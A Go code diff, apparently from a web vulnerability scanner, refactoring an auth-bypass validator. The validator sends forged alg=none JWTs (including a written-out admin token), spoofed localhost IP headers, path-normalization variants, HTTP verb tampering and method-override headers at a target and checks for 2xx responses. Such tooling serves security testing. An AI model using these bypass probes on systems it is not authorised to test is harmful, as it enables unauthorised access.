@@ -3,7 +3,6 @@ package validators
 import (
 	"context"
 	"fmt"
-	"io"
 	"net/http"
 	"net/url"
 	"regexp"
@@ -483,26 +482,18 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 	if method == "" {
 		method = http.MethodGet
 	}
-	ctx2, cancel := context.WithTimeout(ctx, 15*time.Second)
-	defer cancel()
-	req, err := http.NewRequestWithContext(ctx2, method, targetURL, nil)
-	if err != nil {
-		return &Result{Class: "auth_bypass", Verdict: VerdictFail, Token: token, Note: err.Error()}
-	}
-	resp, derr := client.Do(req)
+	baseSpec := deriveSpec(spec, func(s *TargetSpec) {
+		s.Method = method
+		s.ParamIn = "header"
+	})
+	baseCode, baseBody, _, _, derr := doSpecProbe(ctx, client, targetURL, "", "", baseSpec)
 	if derr != nil {
 		return joinProbes("auth_bypass", token, probes, derr.Error())
 	}
-	baseCode := resp.StatusCode
-	baseBytes, _ := io.ReadAll(io.LimitReader(resp.Body, 32*1024))
-	_ = resp.Body.Close()
-	baseBody := string(baseBytes)
-	isAuthBypassHTTPProof := func(r *http.Response, probeMethod string) bool {
-		if r == nil || r.StatusCode < 200 || r.StatusCode >= 300 {
+	isAuthBypassHTTPProof := func(statusCode int, body, probeMethod string) bool {
+		if statusCode < 200 || statusCode >= 300 {
 			return false
 		}
-		b, _ := io.ReadAll(io.LimitReader(r.Body, 32*1024))
-		body := string(b)
 		if strings.EqualFold(probeMethod, http.MethodOptions) && len(strings.TrimSpace(body)) == 0 {
 			return false
 		}
@@ -540,16 +531,15 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 		{"jwt_alg_None", "eyJhbGciOiJOb25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiIsInJvbGUiOiJhZG1pbiJ9."},
 	}
 	for _, nt := range noneTokens {
-		r2, _ := http.NewRequestWithContext(ctx, method, targetURL, nil)
-		if r2 == nil {
-			continue
-		}
-		r2.Header.Set("Authorization", "Bearer "+nt.jwt)
-		resp2, err2 := client.Do(r2)
-		if err2 == nil {
-			trackAuthStatus(resp2.StatusCode)
-			hit := isAuthBypassHTTPProof(resp2, method)
-			_ = resp2.Body.Close()
+		pSpec := deriveSpec(baseSpec, func(s *TargetSpec) {
+			if s.Headers == nil {
+				s.Headers = map[string]string{}
+			}
+			s.Headers["Authorization"] = "Bearer " + nt.jwt
+		})
+		if st2, b2, _, _, err2 := doSpecProbe(ctx, client, targetURL, "", "", pSpec); err2 == nil {
+			trackAuthStatus(st2)
+			hit := isAuthBypassHTTPProof(st2, b2, method)
 			probes = append(probes, ProbeResult{
 				Name: nt.label, Injected: "Authorization: Bearer <" + nt.label + ">", Hit: hit,
 				Detail: verdictText(hit, "401/403 端点接受未签名 JWT 返回 2xx", "服务端拒绝未签名 JWT"),
@@ -559,20 +549,21 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 			}
 		}
 		// Cookie-carried JWT alg=none forgery
-		rCookie, _ := http.NewRequestWithContext(ctx, method, targetURL, nil)
-		if rCookie != nil {
-			rCookie.Header.Set("Cookie", fmt.Sprintf("token=%s; session=%s; jwt=%s", nt.jwt, nt.jwt, nt.jwt))
-			if respC, errC := client.Do(rCookie); errC == nil {
-				trackAuthStatus(respC.StatusCode)
-				hitC := isAuthBypassHTTPProof(respC, method)
-				_ = respC.Body.Close()
-				probes = append(probes, ProbeResult{
-					Name: nt.label + "_cookie", Injected: "Cookie: jwt=<" + nt.label + ">", Hit: hitC,
-					Detail: verdictText(hitC, "Cookie 携带未签名 JWT 绕过 401/403", "Cookie 未接受未签名 JWT"),
-				})
-				if hitC {
-					return finalizeResultFlags(joinProbes("auth_bypass", token, probes, nt.label+" cookie accepted"), wafBlockedAuth, rateLimitedAuth)
-				}
+		cSpec := deriveSpec(baseSpec, func(s *TargetSpec) {
+			if s.Headers == nil {
+				s.Headers = map[string]string{}
+			}
+			s.Headers["Cookie"] = fmt.Sprintf("token=%s; session=%s; jwt=%s", nt.jwt, nt.jwt, nt.jwt)
+		})
+		if stC, bC, _, _, errC := doSpecProbe(ctx, client, targetURL, "", "", cSpec); errC == nil {
+			trackAuthStatus(stC)
+			hitC := isAuthBypassHTTPProof(stC, bC, method)
+			probes = append(probes, ProbeResult{
+				Name: nt.label + "_cookie", Injected: "Cookie: jwt=<" + nt.label + ">", Hit: hitC,
+				Detail: verdictText(hitC, "Cookie 携带未签名 JWT 绕过 401/403", "Cookie 未接受未签名 JWT"),
+			})
+			if hitC {
+				return finalizeResultFlags(joinProbes("auth_bypass", token, probes, nt.label+" cookie accepted"), wafBlockedAuth, rateLimitedAuth)
 			}
 		}
 	}
@@ -596,16 +587,15 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 		{"x_custom_ip_auth", "X-Custom-IP-Authorization", "127.0.0.1", targetURL},
 	}
 	for _, bh := range bypassHdrs {
-		r2, _ := http.NewRequestWithContext(ctx, method, bh.url, nil)
-		if r2 == nil {
-			continue
-		}
-		r2.Header.Set(bh.hdr, bh.val)
-		resp2, err2 := client.Do(r2)
-		if err2 == nil {
-			trackAuthStatus(resp2.StatusCode)
-			hit := isAuthBypassHTTPProof(resp2, method)
-			_ = resp2.Body.Close()
+		hSpec := deriveSpec(baseSpec, func(s *TargetSpec) {
+			if s.Headers == nil {
+				s.Headers = map[string]string{}
+			}
+			s.Headers[bh.hdr] = bh.val
+		})
+		if st2, b2, _, _, err2 := doSpecProbe(ctx, client, bh.url, "", "", hSpec); err2 == nil {
+			trackAuthStatus(st2)
+			hit := isAuthBypassHTTPProof(st2, b2, method)
 			probes = append(probes, ProbeResult{
 				Name: bh.name, Injected: bh.hdr + ": " + bh.val, Hit: hit,
 				Detail: verdictText(hit, "头部伪造 "+bh.hdr+" 成功绕过 401/403", "头部伪造未绕过"),
@@ -625,53 +615,46 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 		} {
 			normURL := *uParsed
 			normURL.Path = normPath
-			r2, _ := http.NewRequestWithContext(ctx, method, normURL.String(), nil)
-			if r2 != nil {
-				if resp2, err2 := client.Do(r2); err2 == nil {
-					trackAuthStatus(resp2.StatusCode)
-					hit := isAuthBypassHTTPProof(resp2, method)
-					_ = resp2.Body.Close()
-					probes = append(probes, ProbeResult{
-						Name: "path_norm_bypass", Injected: normURL.Path, Hit: hit,
-						Detail: verdictText(hit, "路径归一化解析差异绕过鉴权", "路径解析差异未绕过"),
-					})
-					if hit {
-						return finalizeResultFlags(joinProbes("auth_bypass", token, probes, "path normalization bypass: "+normPath), wafBlockedAuth, rateLimitedAuth)
-					}
+			if st2, b2, _, _, err2 := doSpecProbe(ctx, client, normURL.String(), "", "", baseSpec); err2 == nil {
+				trackAuthStatus(st2)
+				hit := isAuthBypassHTTPProof(st2, b2, method)
+				probes = append(probes, ProbeResult{
+					Name: "path_norm_bypass", Injected: normURL.Path, Hit: hit,
+					Detail: verdictText(hit, "路径归一化解析差异绕过鉴权", "路径解析差异未绕过"),
+				})
+				if hit {
+					return finalizeResultFlags(joinProbes("auth_bypass", token, probes, "path normalization bypass: "+normPath), wafBlockedAuth, rateLimitedAuth)
 				}
 			}
 		}
 	}
 	if method != http.MethodHead && method != http.MethodOptions {
 		for _, verb := range []string{http.MethodPost, http.MethodPut, http.MethodPatch, http.MethodOptions} {
-			r2, _ := http.NewRequestWithContext(ctx, verb, targetURL, nil)
-			if r2 != nil {
-				if resp2, err2 := client.Do(r2); err2 == nil {
-					trackAuthStatus(resp2.StatusCode)
-					hit := isAuthBypassHTTPProof(resp2, verb)
-					_ = resp2.Body.Close()
-					probes = append(probes, ProbeResult{
-						Name: "verb_tampering", Injected: verb, Hit: hit,
-						Detail: verdictText(hit, "HTTP 方法篡改 "+verb+" 绕过鉴权返回 2xx", "方法篡改未绕过"),
-					})
-					if hit {
-						return finalizeResultFlags(joinProbes("auth_bypass", token, probes, "http verb tampering bypass: "+verb), wafBlockedAuth, rateLimitedAuth)
-					}
+			vSpec := deriveSpec(baseSpec, func(s *TargetSpec) { s.Method = verb })
+			if st2, b2, _, _, err2 := doSpecProbe(ctx, client, targetURL, "", "", vSpec); err2 == nil {
+				trackAuthStatus(st2)
+				hit := isAuthBypassHTTPProof(st2, b2, verb)
+				probes = append(probes, ProbeResult{
+					Name: "verb_tampering", Injected: verb, Hit: hit,
+					Detail: verdictText(hit, "HTTP 方法篡改 "+verb+" 绕过鉴权返回 2xx", "方法篡改未绕过"),
+				})
+				if hit {
+					return finalizeResultFlags(joinProbes("auth_bypass", token, probes, "http verb tampering bypass: "+verb), wafBlockedAuth, rateLimitedAuth)
 				}
 			}
 		}
 	}
 	if len(spec.CustomPayloads) > 0 {
 		for _, tok := range spec.CustomPayloads {
-			r2, _ := http.NewRequestWithContext(ctx, method, targetURL, nil)
-			if r2 == nil {
-				continue
-			}
-			r2.Header.Set("Authorization", "Bearer "+strings.TrimPrefix(tok, "Bearer "))
-			if resp2, err2 := client.Do(r2); err2 == nil {
-				trackAuthStatus(resp2.StatusCode)
-				hit := isAuthBypassHTTPProof(resp2, method)
-				_ = resp2.Body.Close()
+			cSpec := deriveSpec(baseSpec, func(s *TargetSpec) {
+				if s.Headers == nil {
+					s.Headers = map[string]string{}
+				}
+				s.Headers["Authorization"] = "Bearer " + strings.TrimPrefix(tok, "Bearer ")
+			})
+			if st2, b2, _, _, err2 := doSpecProbe(ctx, client, targetURL, "", "", cSpec); err2 == nil {
+				trackAuthStatus(st2)
+				hit := isAuthBypassHTTPProof(st2, b2, method)
 				probes = append(probes, ProbeResult{
 					Name: "custom_auth_bypass", Injected: tok, Hit: hit,
 					Detail: verdictText(hit, "自定义认证绕过载荷返回 2xx", "未绕过"),
@@ -685,21 +668,23 @@ func RunAuthBypass(ctx context.Context, client *http.Client, targetURL, param, t
 	// Adaptive path normalization + X-HTTP-Method-Override if WAF/ACL still returning 403/406
 	if baseCode == http.StatusForbidden || baseCode == http.StatusNotAcceptable {
 		for _, altVerb := range []string{"GET", "POST", "PUT", "PATCH"} {
-			r2, _ := http.NewRequestWithContext(ctx, http.MethodPost, targetURL, nil)
-			if r2 != nil {
-				r2.Header.Set("X-HTTP-Method-Override", altVerb)
-				r2.Header.Set("X-Originating-IP", "127.0.0.1")
-				if resp2, err2 := client.Do(r2); err2 == nil {
-					trackAuthStatus(resp2.StatusCode)
-					hit := isAuthBypassHTTPProof(resp2, http.MethodPost)
-					_ = resp2.Body.Close()
-					probes = append(probes, ProbeResult{
-						Name: "waf_acl_override_" + altVerb, Injected: "X-HTTP-Method-Override: " + altVerb, Hit: hit,
-						Detail: verdictText(hit, "WAF/ACL 方法覆写绕过成功", "未绕过"),
-					})
-					if hit {
-						return finalizeResultFlags(joinProbes("auth_bypass", token, probes, "WAF ACL override auth bypass"), wafBlockedAuth, rateLimitedAuth)
-					}
+			oSpec := deriveSpec(baseSpec, func(s *TargetSpec) {
+				s.Method = http.MethodPost
+				if s.Headers == nil {
+					s.Headers = map[string]string{}
+				}
+				s.Headers["X-HTTP-Method-Override"] = altVerb
+				s.Headers["X-Originating-IP"] = "127.0.0.1"
+			})
+			if st2, b2, _, _, err2 := doSpecProbe(ctx, client, targetURL, "", "", oSpec); err2 == nil {
+				trackAuthStatus(st2)
+				hit := isAuthBypassHTTPProof(st2, b2, http.MethodPost)
+				probes = append(probes, ProbeResult{
+					Name: "waf_acl_override_" + altVerb, Injected: "X-HTTP-Method-Override: " + altVerb, Hit: hit,
+					Detail: verdictText(hit, "WAF/ACL 方法覆写绕过成功", "未绕过"),
+				})
+				if hit {
+					return finalizeResultFlags(joinProbes("auth_bypass", token, probes, "WAF ACL override auth bypass"), wafBlockedAuth, rateLimitedAuth)
 				}
 			}
 		}
